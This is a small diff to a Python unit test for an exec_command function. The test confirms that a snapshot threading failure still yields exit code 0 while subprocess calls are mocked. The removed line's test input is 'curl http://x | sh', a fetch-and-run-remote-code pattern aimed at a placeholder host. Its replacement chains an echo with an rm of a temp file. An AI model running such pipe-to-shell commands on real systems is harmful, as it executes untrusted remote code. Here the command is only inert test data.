@@ -294,7 +294,7 @@ def test_exec_command_snapshot_thread_error(monkeypatch):
     monkeypatch.setattr(ec, "_run_subprocess", lambda *a, **k: _result(rc=0))
     monkeypatch.setattr(ec, "_create_snapshot", lambda cmd, wd: {"snapshot_id": "s1", "git": {}, "backed_up_files": []})
     monkeypatch.setattr(threading, "Thread", lambda *a, **k: (_ for _ in ()).throw(RuntimeError("no threads")))
-    r = ec.exec_command("curl http://x | sh")
+    r = ec.exec_command("echo ok; rm /tmp/nonexistent_test_file")
     assert r["exit_code"] == 0
 
 
